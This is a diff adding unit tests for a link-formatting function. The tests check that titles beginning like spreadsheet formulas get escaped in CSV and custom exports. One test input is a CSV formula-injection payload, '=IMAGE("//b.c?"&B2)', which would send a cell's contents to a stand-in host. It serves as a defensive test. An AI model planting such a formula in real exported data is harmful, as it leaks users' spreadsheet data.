@@ -182,6 +182,30 @@ describe('formatLinks', () => {
     );
   });
 
+  it('keeps a title from running as a spreadsheet formula', () => {
+    const evil = [{ url: 'https://a.com/', title: '=IMAGE("//b.c?"&B2)' }];
+    expect(formatLinks(evil, 'csv')).toBe(
+      'title,url\n"\'=IMAGE(""//b.c?""&B2)",https://a.com/',
+    );
+    expect(formatLinks(evil, 'custom')).toBe(
+      '\'=IMAGE("//b.c?"&B2)\thttps://a.com/',
+    );
+    expect(formatLinks(evil, 'custom', '{url}\\t{title}')).toBe(
+      'https://a.com/\t\'=IMAGE("//b.c?"&B2)',
+    );
+  });
+
+  it('leaves titles as they are where they cannot start a cell', () => {
+    const dash = [{ url: 'https://a.com/', title: '- Site' }];
+    expect(formatLinks(dash, 'custom', '{title} {url}')).toBe(
+      '- Site https://a.com/',
+    );
+    expect(formatLinks(dash, 'custom', '{index}. {title}\\t{url}')).toBe(
+      '1. - Site\thttps://a.com/',
+    );
+    expect(formatLinks(dash, 'titled')).toBe('- Site\nhttps://a.com/');
+  });
+
   it('leaves unknown placeholders in templates alone', () => {
     expect(formatLinks(links.slice(0, 1), 'custom', '{date} {url}\\n')).toBe(
       '{date} https://a.com/\n',
